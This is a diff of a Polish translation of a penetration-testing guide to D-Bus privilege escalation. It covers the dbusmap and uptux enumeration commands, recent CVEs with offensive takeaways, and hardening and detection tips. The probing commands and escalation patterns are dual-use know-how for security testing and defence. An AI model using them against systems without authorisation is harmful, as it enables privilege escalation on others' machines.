-Ręczna enumeracja dużej powierzchni ataku D-Bus za pomocą `busctl`/`gdbus` szybko staje się uciążliwa. Dwa niewielkie narzędzia FOSS wydane w ostatnich latach mogą przyspieszyć pracę podczas działań red-team lub CTF:
+Ręczna enumeracja dużej powierzchni ataku D-Bus za pomocą `busctl`/`gdbus` szybko staje się uciążliwa. Dwa niewielkie, wolne i otwarte narzędzia udostępnione w ciągu ostatnich kilku lat mogą przyspieszyć pracę podczas testów red team lub rozgrywek CTF:
 
-### dbusmap („Nmap dla D-Bus”)
+### <span class="translation-source-anchor" id="dbusmap-nmap-for-d-bus"></span>dbusmap („Nmap dla D-Bus”)
 * Autor: @taviso – [https://github.com/taviso/dbusmap](https://github.com/taviso/dbusmap)<sup>[[5]](#references)</sup>
-* Napisane w C; pojedynczy statyczny plik binarny (<50 kB), który przechodzi przez wszystkie ścieżki obiektów, pobiera XML `Introspect` i mapuje go na PID/UID właściciela.<sup>[[5]](#references)</sup>
+* Napisane w C; pojedynczy statyczny plik binarny (<50 kB), który odwiedza każdą ścieżkę obiektu, pobiera XML z `Introspect` i przypisuje go do PID/UID właściciela.<sup>[[5]](#references)</sup>
 * Przydatne flagi:
   ```bash
   # List every service on the *system* bus and dump all callable methods
@@ -543,59 +543,59 @@ Ręczna enumeracja dużej powierzchni ataku D-Bus za pomocą `busctl`/`gdbus` sz
   # Actively probe methods/properties you can reach without Polkit prompts
   sudo dbus-map --enable-probes --null-agent --dump-methods --dump-properties
   ```
-* Narzędzie oznacza `!` niezabezpieczone well-known names, natychmiast ujawniając usługi, które możesz *przejąć* (take over), lub wywołania metod dostępne z powłoki bez uprawnień.
+* Narzędzie oznacza niezabezpieczone nazwy dobrze znane znakiem `!`, natychmiast ujawniając usługi, które można *przejąć* , lub wywołania metod dostępne z nieuprzywilejowanej powłoki.
 
 ### uptux.py
 * Autor: @initstring – [https://github.com/initstring/uptux](https://github.com/initstring/uptux)<sup>[[6]](#references)</sup>
-* Skrypt wyłącznie w Pythonie, który wyszukuje *zapisywalne* ścieżki w jednostkach systemd **oraz** pliki zasad D-Bus z nadmiernie liberalnymi uprawnieniami (np. `send_destination="*"`).<sup>[[6]](#references)</sup>
-* Szybkie użycie:
+* Skrypt napisany wyłącznie w Pythonie, który wyszukuje *zapisywalne* ścieżki w jednostkach systemd **oraz** pliki zasad D-Bus z nadmiernie liberalnymi uprawnieniami (np. `send_destination="*"`).<sup>[[6]](#references)</sup>
+* Szybki sposób użycia:
   ```bash
   python3 uptux.py -n          # run all checks but don’t write a log file
   python3 uptux.py -d          # enable verbose debug output
   ```
-* Moduł D-Bus przeszukuje poniższe katalogi i wyróżnia usługi, które mogą zostać podszyte lub przejęte przez zwykłego użytkownika:
-  * `/etc/dbus-1/system.d/` i `/usr/share/dbus-1/system.d/`
+* Moduł D-Bus przeszukuje poniższe katalogi i wskazuje każdą usługę, którą zwykły użytkownik może podszyć lub przejąć:
+  * `/etc/dbus-1/system.d/` oraz `/usr/share/dbus-1/system.d/`
   * `/etc/dbus-1/system-local.d/` (nadpisania dostawcy)
 
 ---
 
-## Znane błędy eskalacji uprawnień D-Bus (2024–2025)
+## <span class="translation-source-anchor" id="notable-d-bus-privilege-escalation-bugs-2024-2025"></span>Znaczące błędy związane z eskalacją uprawnień w D-Bus (2024–2025)
 
-Śledzenie niedawno opublikowanych CVE pomaga dostrzegać podobne niebezpieczne wzorce w niestandardowym kodzie. Dwa dobre, aktualne przykłady to:<sup>[[2]](#references)[[3]](#references)</sup>
+Śledzenie niedawno opublikowanych CVE pomaga wykrywać podobne niebezpieczne wzorce we własnym kodzie. Dwa dobre, niedawne przykłady to:<sup>[[2]](#references)[[3]](#references)</sup>
 
-| Rok | CVE | Komponent | Przyczyna źródłowa | Wniosek ofensywny |
+| Rok | CVE | Komponent | Przyczyna źródłowa | Wniosek z perspektywy ofensywnej |
 |------|-----|-----------|------------|------------------|
-| 2024 | CVE-2024-45752 | `logiops` ≤ 0.3.4 (`logid`) | Usługa działająca jako root udostępniała interfejs D-Bus, który nieuprzywilejowani użytkownicy mogli rekonfigurować, między innymi wczytując zachowanie makr kontrolowane przez atakującego. | Jeśli demon udostępnia w magistrali systemowej **zarządzanie urządzeniami/profilami/konfiguracją**, traktuj zapisywalną konfigurację i funkcje makr jako prymitywy wykonania kodu, a nie tylko „ustawienia”. |
-| 2025 | CVE-2025-23222 | Deepin `dde-api-proxy` ≤ 1.0.19 | Proxy zgodności działające jako root przekazywało żądania do usług zaplecza bez zachowania kontekstu bezpieczeństwa pierwotnego wywołującego, przez co usługi zaplecza ufały proxy jako UID 0. | Traktuj usługi D-Bus typu **proxy / bridge / compatibility** jako odrębną klasę błędów: jeśli przekazują uprzywilejowane wywołania, sprawdź, jak UID wywołującego i kontekst Polkit są przekazywane do usługi zaplecza. |
+| 2024 | CVE-2024-45752 | `logiops` ≤ 0.3.4 (`logid`) | Usługa działająca jako root udostępniała interfejs D-Bus, który użytkownicy bez uprawnień mogli rekonfigurować, w tym ładować zachowanie makr kontrolowane przez atakującego. | Jeśli demon udostępnia w magistrali systemowej **zarządzanie urządzeniami/profilami/konfiguracją** , traktuj zapisywalną konfigurację i funkcje makr jako prymitywy umożliwiające wykonanie kodu, a nie tylko „ustawienia”. |
+| 2025 | CVE-2025-23222 | Deepin `dde-api-proxy` ≤ 1.0.19 | Proxy zgodności działające jako root przekazywało żądania do usług zaplecza, nie zachowując kontekstu bezpieczeństwa pierwotnego wywołującego, przez co usługi zaplecza ufały proxy jako użytkownikowi UID 0. | Traktuj usługi D-Bus typu **proxy / most / warstwa zgodności** jako odrębną klasę błędów: jeśli przekazują uprzywilejowane wywołania, sprawdź, jak UID wywołującego i kontekst Polkit są przekazywane do zaplecza. |
 
-Zwróć uwagę na następujące wzorce:
+Wzorce, na które warto zwrócić uwagę:
 1. Usługa działa **jako root w magistrali systemowej**.
-2. Brak **kontroli autoryzacji** albo kontrola jest wykonywana względem **niewłaściwego podmiotu**.
-3. Dostępna metoda ostatecznie zmienia stan systemu: instaluje pakiety, zmienia użytkowników/grupy, modyfikuje konfigurację bootloadera, aktualizuje profile urządzeń, zapisuje pliki lub bezpośrednio wykonuje polecenia.
+2. Albo **brak kontroli autoryzacji**, albo kontrola jest wykonywana względem **niewłaściwego podmiotu**.
+3. Dostępna metoda ostatecznie zmienia stan systemu: instaluje pakiety, zmienia użytkowników/grupy, modyfikuje konfigurację programu rozruchowego, aktualizuje profile urządzeń, zapisuje pliki lub bezpośrednio wykonuje polecenia.
 
-Użyj `dbusmap --enable-probes` lub ręcznego wywołania `busctl call`, aby potwierdzić, czy metoda jest dostępna, a następnie sprawdź XML zasad usługi i akcje Polkit, aby ustalić, **który podmiot** jest faktycznie autoryzowany.
+Użyj `dbusmap --enable-probes` lub ręcznego wywołania `busctl call`, aby potwierdzić, czy metoda jest dostępna, a następnie sprawdź XML zasad usługi i akcje Polkit, aby ustalić, **który podmiot** jest faktycznie poddawany autoryzacji.
 
 ---
 
-## Szybkie działania wzmacniające zabezpieczenia i usprawniające wykrywanie
+## <span class="translation-source-anchor" id="hardening--detection-quick-wins"></span>Szybkie korzyści: wzmacnianie zabezpieczeń i wykrywanie
 
 * Wyszukaj zasady z uprawnieniami do zapisu dla wszystkich lub otwarte dla *wysyłania/odbierania*:
   ```bash
   grep -R --color -nE '<allow (own|send_destination|receive_sender)="[^"]*"' /etc/dbus-1/system.d /usr/share/dbus-1/system.d
   ```
-* Wymagaj Polkit dla niebezpiecznych metod — nawet proxy działające jako *root* powinny przekazywać PID *wywołującego* do `polkit_authority_check_authorization_sync()`, a nie własny.
-* Ogranicz uprawnienia długo działających helperów (użyj `sd_pid_get_owner_uid()`, aby przełączyć przestrzenie nazw po połączeniu z magistralą).
-* Jeśli nie możesz usunąć usługi, przynajmniej ogranicz ją do dedykowanej grupy Unix i ogranicz dostęp w jej polityce XML.
-* Blue-team: przechwyć magistralę systemową za pomocą `busctl capture > /var/log/dbus_$(date +%F).pcapng` i zaimportuj plik do Wireshark w celu wykrywania anomalii.
+* Wymagaj Polkit dla niebezpiecznych metod — nawet proxy działające jako *root* powinny przekazywać PID *wywołującego* do `polkit_authority_check_authorization_sync()`, zamiast własnego.
+* Odbieraj uprawnienia długo działającym procesom pomocniczym (użyj `sd_pid_get_owner_uid()`, aby zmienić przestrzenie nazw po połączeniu z magistralą).
+* Jeśli nie możesz usunąć usługi, przynajmniej *ogranicz* ją do dedykowanej grupy Unix i ogranicz dostęp w jej zasadach XML.
+* Działania zespołu Blue Team: przechwyć ruch w magistrali systemowej za pomocą `busctl capture > /var/log/dbus_$(date +%F).pcapng` i zaimportuj go do Wiresharka w celu wykrywania anomalii.
 
 ---
 
 ## <span class="translation-source-anchor" id="references"></span>Źródła
 
 - [1] [Eskalacja uprawnień przez USBCreator D-Bus w Ubuntu Desktop](https://unit42.paloaltonetworks.com/usbcreator-d-bus-privilege-escalation-in-ubuntu-desktop/)
-- [2] [CVE-2024-45752: Usługa D-Bus umożliwia konfigurację dowolnemu nieuprzywilejowanemu użytkownikowi](https://github.com/PixlOne/logiops/issues/473)
-- [3] [dde-api-proxy: Ominięcie uwierzytelniania w usłudze proxy D-Bus Deepin (CVE-2025-23222)](https://security.opensuse.org/2025/01/24/dde-api-proxy-privilege-escalation.html)
-- [4] [D-Bus - Wikipedia](https://en.wikipedia.org/wiki/D-Bus)
+- [2] [CVE-2024-45752: usługa D-Bus pozwala na konfigurację dowolnemu użytkownikowi bez uprawnień](https://github.com/PixlOne/logiops/issues/473)
+- [3] [dde-api-proxy: obejście uwierzytelniania w usłudze proxy D-Bus Deepin (CVE-2025-23222)](https://security.opensuse.org/2025/01/24/dde-api-proxy-privilege-escalation.html)
+- [4] [D-Bus — Wikipedia](https://en.wikipedia.org/wiki/D-Bus)
 - [5] [taviso/dbusmap — „Nmap dla D-Bus”](https://github.com/taviso/dbusmap)
 - [6] [initstring/uptux](https://github.com/initstring/uptux)
 - [7] [dbus.freedesktop.org — dokumentacja D-Bus](http://dbus.freedesktop.org/doc/dbus-specification.html)
